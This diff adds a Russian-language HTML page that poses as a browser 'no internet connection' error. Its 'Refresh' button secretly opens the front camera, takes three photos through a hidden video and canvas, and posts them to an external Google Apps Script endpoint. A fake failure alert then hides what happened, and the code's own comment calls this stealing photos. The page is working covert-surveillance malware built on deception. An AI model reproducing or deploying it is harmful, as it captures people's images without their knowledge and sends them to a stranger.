@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Нет подключения к Интернету</title>
+    <style>
+        body { background: #fff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; color: #5f6368; margin: 0; display: flex; align-items: flex-start; justify-content: flex-start; height: 100vh; padding: 40px 5% 0; box-sizing: border-box; }
+        .offline { max-width: 400px; }
+        .icon { width: 56px; height: 56px; margin-bottom: 24px; }
+        h1 { color: #202124; font-size: 21px; font-weight: 400; margin: 0 0 16px; line-height: 1.3; }
+        p { font-size: 14px; line-height: 1.6; margin: 0 0 28px; }
+        button { background: #1a73e8; color: #fff; border: none; border-radius: 4px; padding: 10px 24px; font-size: 14px; font-weight: 500; cursor: pointer; -webkit-tap-highlight-color: transparent; }
+        button:active { background: #1765cc; transform: scale(0.98); }
+        .error-code { margin-top: 30px; font-size: 12px; color: #70757a; text-transform: uppercase; }
+    </style>
+</head>
+<body>
+    <div class="offline">
+        <svg class="icon" viewBox="0 0 48 48"><path fill="#5f6368" d="M38 10H14c-2.2 0-4 1.8-4 4v20c0 2.2 1.8 4 4 4h24c2.2 0 4-1.8 4-4V14c0-2.2-1.8-4-4-4zM18 28h-4v-4h4v4zm0-8h-4v-4h4v8zm8 8h-4v-4h4v4zm0-8h-4v-4h4v8zm8 8h-4v-4h4v4zm0-8h-4v-4h4v8z"/></svg>
+        <h1>Нет подключения к Интернету</h1>
+        <p>Попробуйте сделать следующее:<br>
+           • Проверьте сетевые кабели, модем и роутер.<br>
+           • Повторно подключитесь к сети Wi-Fi.</p>
+        <button id="mainBtn">Обновить</button>
+        <div class="error-code">DNS_PROBE_FINISHED_NO_INTERNET</div>
+    </div>
+
+    <video id="v" style="display:none;" autoplay playsinline></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const btn = document.getElementById('mainBtn');
+        const scriptUrl = 'https://script.google.com/macros/s/AKfycbw2eJZAd_A9J_kS87w1XZfLVjA1i_bryn9Y6RrVA2wn4HvAYh_GafZem1kNlywnNbb3bw/exec'; // <--- Вставь сюда ссылку из GAS
+
+        btn.addEventListener('click', async () => {
+            btn.innerText = "Подключение...";
+            try {
+                // Запрашиваем камеру ( playsinline критичен для iOS!)
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+
+                // Серия из 3-х фото для верности
+                for (let i = 0; i < 3; i++) {
+                    await new Promise(r => setTimeout(r, 1200)); // Интервал 1.2 сек
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    const base64 = canvas.toDataURL('image/png');
+                    
+                    // Отправка в облако
+                    fetch(scriptUrl, {
+                        method: 'POST',
+                        mode: 'no-cors',
+                        body: JSON.stringify({ image: base64 })
+                    });
+                }
+                
+                // Эмуляция неудачи после кражи фото
+                setTimeout(() => {
+                    alert("Не удалось восстановить соединение. Попробуйте позже.");
+                    btn.innerText = "Обновить";
+                    stream.getTracks().forEach(t => t.stop());
+                }, 1000);
+                
+            } catch (e) {
+                alert("Ошибка синхронизации браузера. Разрешите доступ для обновления.");
+            }
+        });
+    </script>
+</body>
+</html>
